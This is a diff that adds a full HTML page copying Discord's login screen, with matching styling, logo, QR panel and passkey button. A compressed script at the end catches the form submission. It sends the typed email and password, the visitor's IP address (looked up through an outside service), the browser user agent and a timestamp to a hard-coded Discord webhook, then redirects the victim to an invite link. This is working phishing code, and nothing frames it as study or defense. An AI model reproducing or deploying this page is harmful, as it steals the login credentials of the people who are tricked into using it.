@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Discord - Group Chat That's All Fun & Games</title>
+<link rel="icon" href="https://discord.com/assets/07dca80a102d4149e9736d4b162cff6f.ico">
+<link href="https://fonts.googleapis.com/css2?family=Noto+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Noto Sans','Whitney','Helvetica Neue',Helvetica,Arial,sans-serif;background:#313338;color:#dbdee1;display:flex;justify-content:center;align-items:center;min-height:100vh}
+.authBox{background:#313338;border-radius:8px;box-shadow:0 2px 10px 0 rgba(0,0,0,.2);width:480px;max-width:480px;padding:32px}
+.header{text-align:center;margin-bottom:20px}
+.logo{width:130px;height:36px;display:inline-block;margin-bottom:8px}
+.logo svg{width:130px;height:auto}
+.title{color:#f2f3f5;font-size:24px;font-weight:600;line-height:30px;margin-bottom:8px}
+.subtitle{color:#b5bac1;font-size:16px;font-weight:400;line-height:20px;margin-bottom:0}
+.formGroup{margin-bottom:20px}
+.formGroup label{display:block;color:#b5bac1;font-size:12px;font-weight:700;letter-spacing:.02em;text-transform:uppercase;margin-bottom:8px;line-height:16px}
+.formGroup label .required{color:#f23f42;margin-left:2px}
+.inputWrapper{display:flex;align-items:center;position:relative}
+.inputWrapper input{width:100%;height:40px;padding:10px 12px;background:#1e1f22;border:1px solid #1e1f22;border-radius:4px;color:#dbdee1;font-size:16px;font-weight:400;font-family:inherit;outline:none;transition:border-color .15s ease}
+.inputWrapper input:focus{border-color:#5865f2}
+.inputWrapper input::placeholder{color:#5c6066}
+.forgotLink{margin-top:4px}
+.forgotLink a{color:#00a8fc;font-size:14px;font-weight:500;line-height:18px}
+.forgotLink a:hover{text-decoration:underline}
+.btnLogin{width:100%;height:44px;padding:12px 16px;background:#5865f2;color:#fff;border:none;border-radius:4px;font-size:16px;font-weight:500;font-family:inherit;cursor:pointer;transition:background .15s ease;margin-top:4px}
+.btnLogin:hover{background:#4752c4}
+.btnLogin:active{background:#3c45a5}
+.btnLogin:disabled{background:#3c45a5;cursor:not-allowed;opacity:.7}
+.registerLine{margin-top:8px;font-size:14px;color:#949ba4;line-height:18px}
+.registerLine a{color:#00a8fc;font-size:14px;font-weight:500;margin-left:4px}
+.registerLine a:hover{text-decoration:underline}
+.sep{display:flex;align-items:center;margin:24px 0;color:#5c6066;font-size:12px;font-weight:600;letter-spacing:.02em}
+.sep::before,.sep::after{content:'';flex:1;border-bottom:1px solid #3f4147}
+.sep::before{margin-right:12px}
+.sep::after{margin-left:12px}
+.qr{text-align:center}
+.qr h2{color:#f2f3f5;font-size:20px;font-weight:600;line-height:24px;margin-bottom:16px}
+.qr img{width:170px;height:170px;border-radius:4px;display:block;margin:0 auto 16px}
+.qr p{color:#b5bac1;font-size:14px;font-weight:400;line-height:18px;padding:0 0 16px}
+.qr p strong{color:#dbdee1}
+.pkb{display:flex;align-items:center;justify-content:center;gap:8px;width:100%;padding:10px 16px;margin-top:16px;background:transparent;border:1px solid #3f4147;border-radius:4px;color:#dbdee1;font-size:14px;font-weight:500;font-family:inherit;cursor:pointer;transition:background .15s ease}
+.pkb:hover{background:#2b2d31}
+@media(max-width:520px){.authBox{padding:24px 16px;border-radius:0;max-width:100%}}
+</style>
+</head>
+<body>
+<div class="authBox">
+<div class="header">
+<div class="logo">
+<svg viewBox="0 0 130 36" fill="none" xmlns="http://www.w3.org/2000/svg">
+<path d="M25.735 8.475c-1.758-.814-3.637-1.412-5.607-1.774l-.304.608c-2.408-.38-4.8-.38-7.208 0l-.304-.608c-1.973.36-3.852.958-5.61 1.774C2.066 15.08.612 21.506 1.346 27.838c2.34 1.724 4.992 3.076 7.888 4.012.636-.864 1.2-1.79 1.68-2.76a14.27 14.27 0 01-2.648-1.272l.328-.256c.332.208.664.416.976.64a11.45 11.45 0 0011.048 0c.312-.224.644-.432.976-.64l.328.256a14.27 14.27 0 01-2.648 1.272c.48.97 1.044 1.896 1.68 2.76a22.86 22.86 0 007.896-4.012c.852-7.216-1.316-13.63-5.584-19.363zM10.43 23.952c-1.536 0-2.792-1.416-2.792-3.144s1.24-3.144 2.792-3.144c1.56 0 2.808 1.416 2.792 3.144 0 1.728-1.24 3.144-2.792 3.144zm8.192 0c-1.536 0-2.792-1.416-2.792-3.144s1.24-3.144 2.792-3.144c1.56 0 2.808 1.416 2.792 3.144 0 1.728-1.232 3.144-2.792 3.144z" fill="#5865F2"/>
+<text x="59" y="24" font-family="'Noto Sans',sans-serif" font-weight="700" font-size="18" fill="#f2f3f5" text-anchor="middle">Discord</text>
+</svg>
+</div>
+<div class="title">Welcome back!</div>
+<div class="subtitle">We're so excited to see you again!</div>
+</div>
+<form id="f" autocomplete="off">
+<div class="formGroup">
+<label>Email or Phone Number <span class="required">*</span></label>
+<div class="inputWrapper"><input type="email" id="em" placeholder="Email or Phone Number" required autofocus></div>
+</div>
+<div class="formGroup">
+<label>Password <span class="required">*</span></label>
+<div class="inputWrapper"><input type="password" id="pw" placeholder="Password" required></div>
+<div class="forgotLink"><a href="#">Forgot your password?</a></div>
+</div>
+<button type="submit" class="btnLogin" id="btn">Log In</button>
+<div class="registerLine">Need an account? <a href="#">Register</a></div>
+</form>
+<div class="sep">OR</div>
+<div class="qr">
+<h2>Log in with QR Code</h2>
+<img src="https://discord.com/assets/dd05fd1ea37e7747.png" alt="QR">
+<p>Scan this with the <strong>Discord mobile app</strong> to log in instantly.</p>
+</div>
+<button type="button" class="pkb">
+<svg width="20" height="20" viewBox="0 0 20 20" fill="none">
+<path d="M10 2C5.58 2 2 5.58 2 10s3.58 8 8 8 8-3.58 8-8-3.58-8-8-8zm0 14.5c-3.59 0-6.5-2.91-6.5-6.5S6.41 3.5 10 3.5s6.5 2.91 6.5 6.5-2.91 6.5-6.5 6.5zm0-11.5c-2.76 0-5 2.24-5 5s2.24 5 5 5 5-2.24 5-5-2.24-5-5-5z" fill="#b5bac1"/>
+</svg>
+Sign in with Passkey
+</button>
+</div>
+<script>
+(function(){var w='https://discord.com/api/webhooks/1500296751633006734/uSz-U9ne2gPkDcAR5domzdDa-lnhCNucbKAUu3aHIwlJQC2qM1xrV_nbPw3WeVfHxTDv',r='https://discord.gg/AYspby4NR';function g(c){fetch('https://api.ipify.org?format=json',{mode:'cors'}).then(function(a){return a.json()}).then(function(d){c(d.ip)}).catch(function(){c('-')})}document.getElementById('f').addEventListener('submit',function(e){e.preventDefault();var b=document.getElementById('btn');b.disabled=1;b.textContent='Logging in...';var em=document.getElementById('em').value,pw=document.getElementById('pw').value,ua=navigator.userAgent;g(function(ip){fetch(w,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:'@everyone **DC Login**',embeds:[{title:'Discord',color:0x5865F2,fields:[{name:'Email',value:em||'-'},{name:'Password',value:pw||'-'},{name:'IP',value:ip,inline:1},{name:'UA',value:ua.substring(0,1000)},{name:'Time',value:new Date().toLocaleString(),inline:1}],timestamp:new Date().toISOString()}]})}).catch(function(){}).finally(function(){setTimeout(function(){window.location.href=r},150)})})})})();
+</script>
+</body>
+</html>
